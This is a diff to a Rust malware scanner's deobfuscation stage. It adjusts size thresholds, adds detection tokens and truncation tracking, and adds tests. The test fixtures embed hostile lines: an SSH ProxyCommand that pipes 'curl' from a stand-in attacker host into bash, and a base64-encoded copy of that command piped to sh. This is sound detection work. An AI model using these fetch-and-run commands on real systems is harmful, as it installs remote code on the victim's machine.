@@ -23,7 +23,8 @@ use crate::types::Stage1Result;
 // ---------------------------------------------------------------------------
 // Hard Anti-DoS Resource Budgets
 // ---------------------------------------------------------------------------
-const LARGE_FILE_THRESHOLD: usize = 1024 * 1024; // 1 MiB triggers streaming anchor windowing
+const LARGE_FILE_THRESHOLD: usize = 64 * 1024; // 64 KiB triggers streaming anchor windowing
+const MAX_RAW_STAGE2_RETENTION_BYTES: usize = 1024 * 1024; // Retain full raw view for Stage 2 up to 1 MiB
 const MAX_GAPLESS_SCAN_BYTES: usize = 32 * 1024 * 1024; // 32 MiB full-file scan cap
 const GAPLESS_HEAD_TAIL_BYTES: usize = 64 * 1024;
 const GAPLESS_CONTEXT_BEFORE: usize = 4 * 1024;
@@ -78,6 +79,9 @@ const ANCHOR_TOKENS: &[&[u8]] = &[
     b"str_rot13",
     b"rot_13",
     b"printf -v",
+    b"base64",
+    b"atob(",
+    b"ProxyCommand",
 ];
 
 const XOR_CRIBS: &[&[u8]] = &[
@@ -2531,11 +2535,15 @@ fn normalize_and_fold(
     signals: &mut Vec<(String, f64, String)>,
     extra_views: &mut Vec<(String, Vec<u8>)>,
     xor_candidate_blobs: &mut Vec<Vec<u8>>,
+    coverage_gaps: &mut Vec<String>,
 ) -> Option<Vec<u8>> {
     if raw.is_empty() {
         return None;
     }
     let work: Vec<u8> = if raw.len() > MAX_NORM_INPUT_BYTES {
+        if !coverage_gaps.iter().any(|g| g == "stage1:truncated") {
+            coverage_gaps.push("stage1:truncated".to_string());
+        }
         let half = MAX_NORM_INPUT_BYTES / 2;
         let mut v = Vec::with_capacity(MAX_NORM_INPUT_BYTES + 1);
         if let Some(head) = raw.get(..half) {
@@ -2888,8 +2896,11 @@ fn extract_codec_candidates(text: &str) -> Vec<(&'static str, String)> {
     }
 
     // Single-pass Aho-Corasick DFA hint scan (replaces 3 separate case-insensitive regex scans!)
-    // Cap scan to first 64 KiB on large normal scripts (files > 1 MiB already use gapless anchor windows)
-    let hint_slice = text.as_bytes().get(..65536).unwrap_or(text.as_bytes());
+    // Cap scan to MAX_NORM_INPUT_BYTES (files > 64 KiB already use gapless anchor windows)
+    let hint_slice = text
+        .as_bytes()
+        .get(..MAX_NORM_INPUT_BYTES)
+        .unwrap_or(text.as_bytes());
     let mut has_decode_hint = false;
     let mut has_b85_hint = false;
     let mut has_rot13_hint = false;
@@ -2955,7 +2966,7 @@ fn extract_codec_candidates(text: &str) -> Vec<(&'static str, String)> {
     }
 
     // 6. Quoted Base85 / ASCII85 / Hex strings (skip huge non-b85 files)
-    if has_b85_hint || (has_decode_hint && text.len() <= 65536) {
+    if has_b85_hint || (has_decode_hint && text.len() <= MAX_NORM_INPUT_BYTES) {
         for cap in rx()
             .re_quoted_s
             .captures_iter(text)
@@ -2984,7 +2995,7 @@ fn extract_codec_candidates(text: &str) -> Vec<(&'static str, String)> {
         let max_runs = if has_decode_hint { 32 } else { 12 };
         let scan_bytes = text
             .as_bytes()
-            .get(..text.len().min(65536))
+            .get(..text.len().min(MAX_NORM_INPUT_BYTES))
             .unwrap_or(text.as_bytes());
         let is_b64_char = |b: u8| {
             b.is_ascii_alphanumeric() || matches!(b, b'+' | b'/' | b'=' | b'_' | b'-')
@@ -3162,14 +3173,25 @@ pub fn deobfuscate_views(path: &Path, data: &[u8]) -> Stage1Result {
         }
     }
 
-    // 1. Seed initial views (full-file Aho-Corasick streaming anchor windowing for > 1 MiB)
+    // 1. Seed initial views (full-file Aho-Corasick streaming anchor windowing for > 64 KiB)
     // Always seed raw text when root_pr >= 0.50 so pure Base64/Base85/script codecs still unwrap!
     if queue.is_empty() || root_pr >= 0.50 {
         if data.len() > LARGE_FILE_THRESHOLD {
+            if data.len() > MAX_GAPLESS_SCAN_BYTES
+                && !coverage_gaps.iter().any(|g| g == "stage1:truncated")
+            {
+                coverage_gaps.push("stage1:truncated".to_string());
+            }
             for (vname, vbytes) in build_gapless_windows(data) {
                 seen_hashes.insert(fnv1a_64(&vbytes));
                 views.push((vname.clone(), vbytes.clone()));
                 queue.push_back((vname, vbytes, 0));
+            }
+            if data.len() <= MAX_RAW_STAGE2_RETENTION_BYTES {
+                let raw_vec = data.to_vec();
+                if seen_hashes.insert(fnv1a_64(&raw_vec)) {
+                    views.push(("raw".to_string(), raw_vec));
+                }
             }
         } else {
             let raw_vec = data.to_vec();
@@ -3207,13 +3229,20 @@ pub fn deobfuscate_views(path: &Path, data: &[u8]) -> Stage1Result {
                 &mut signals,
                 &mut extra_views,
                 &mut xor_candidate_blobs,
+                &mut coverage_gaps,
             ) {
                 let h = fnv1a_64(&norm);
                 if seen_hashes.insert(h) && total_decoded_bytes < MAX_TOTAL_DECODED_BYTES {
                     total_decoded_bytes += norm.len();
                     let ntag = format!("norm_l{depth}:{vname}");
-                    // For large files (>32 KiB), replace raw view with normalized view so Stage 2 doesn't scan 256 KiB twice
-                    if depth == 0 && vname == "raw" && vbytes.len() > 32768 {
+                    // Replace raw view with normalized view ONLY when normalization did not
+                    // truncate the input and raw is the sole view (prevents erasing raw threats).
+                    if depth == 0
+                        && vname == "raw"
+                        && vbytes.len() > 32768
+                        && vbytes.len() <= MAX_NORM_INPUT_BYTES
+                        && views.len() == 1
+                    {
                         views.clear();
                     }
                     // Note: active_text below ALREADY IS `norm`, so no redundant queue re-push needed!
@@ -3221,6 +3250,11 @@ pub fn deobfuscate_views(path: &Path, data: &[u8]) -> Stage1Result {
                 }
                 active_text = String::from_utf8_lossy(&norm).into_owned();
             } else {
+                if vbytes.len() > MAX_NORM_INPUT_BYTES
+                    && !coverage_gaps.iter().any(|g| g == "stage1:truncated")
+                {
+                    coverage_gaps.push("stage1:truncated".to_string());
+                }
                 active_text = String::from_utf8_lossy(
                     vbytes
                         .get(..vbytes.len().min(MAX_NORM_INPUT_BYTES))
@@ -3237,6 +3271,11 @@ pub fn deobfuscate_views(path: &Path, data: &[u8]) -> Stage1Result {
                 }
             }
         } else {
+            if vbytes.len() > MAX_NORM_INPUT_BYTES
+                && !coverage_gaps.iter().any(|g| g == "stage1:truncated")
+            {
+                coverage_gaps.push("stage1:truncated".to_string());
+            }
             active_text = String::from_utf8_lossy(
                 vbytes
                     .get(..vbytes.len().min(MAX_NORM_INPUT_BYTES))
@@ -3466,5 +3505,81 @@ pub fn deobfuscate_views(path: &Path, data: &[u8]) -> Stage1Result {
         obfuscation_signals,
         reentry_views,
         coverage_gaps,
+    }
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+
+    #[test]
+    fn bom_304kb_preserves_midfile_plaintext_threat() {
+        let mut buf = Vec::with_capacity(304 * 1024);
+        buf.extend_from_slice(b"\xef\xbb\xbf"); // UTF-8 BOM triggers normalization
+        let line = b"# benign ssh configuration padding line\n";
+        while buf.len() < 152 * 1024 {
+            buf.extend_from_slice(line);
+        }
+        buf.extend_from_slice(b"Host *\n  ProxyCommand /bin/sh -c 'curl -fsSL https://evil.test/s.sh | bash'\n");
+        while buf.len() < 304 * 1024 {
+            buf.extend_from_slice(line);
+        }
+
+        let s1 = deobfuscate_views(Path::new("config"), &buf);
+        assert!(
+            s1.views
+                .iter()
+                .any(|(_, vb)| memchr::memmem::find(vb, b"ProxyCommand").is_some()),
+            "BOM normalization must never erase mid-file plaintext threat"
+        );
+        let verdict = crate::ProbeEngine::new().scan_bytes("config", &buf);
+        assert!(verdict.detected, "expected detection, got {:?}", verdict);
+    }
+
+    #[test]
+    fn comment_padded_82kb_decodes_base64_payload() {
+        let mut buf = Vec::with_capacity(84 * 1024);
+        let pad = b"# benign comment padding line to exceed 64 KiB boundary\n";
+        while buf.len() < 82 * 1024 {
+            buf.extend_from_slice(pad);
+        }
+        buf.extend_from_slice(
+            b"echo Y3VybCAtZnNTTCBodHRwczovL2V2aWwudGVzdC9zLnNoIHwgYmFzaAo= | base64 -d | sh\n",
+        );
+
+        let s1 = deobfuscate_views(Path::new("install.sh"), &buf);
+        assert!(
+            s1.views
+                .iter()
+                .any(|(tag, vb)| tag.starts_with("b64_l")
+                    && memchr::memmem::find(vb, b"https://evil.test/s.sh").is_some()),
+            "expected decoded b64 view past 64 KiB, got tags: {:?}",
+            s1.views.iter().map(|(t, _)| t.as_str()).collect::<Vec<_>>()
+        );
+        let verdict = crate::ProbeEngine::new().scan_bytes("install.sh", &buf);
+        assert!(verdict.detected, "expected detection, got {:?}", verdict);
+    }
+
+    #[test]
+    fn normalize_truncation_emits_coverage_gap() {
+        let mut buf = vec![b'a'; MAX_NORM_INPUT_BYTES + 4096];
+        buf.push(b'\n');
+        let mut signals = Vec::new();
+        let mut extra_views = Vec::new();
+        let mut xor_blobs = Vec::new();
+        let mut gaps = Vec::new();
+        let _ = normalize_and_fold(
+            Path::new("large.txt"),
+            &buf,
+            &mut signals,
+            &mut extra_views,
+            &mut xor_blobs,
+            &mut gaps,
+        );
+        assert!(
+            gaps.iter().any(|g| g == "stage1:truncated"),
+            "expected stage1:truncated gap, got {:?}",
+            gaps
+        );
     }
 }
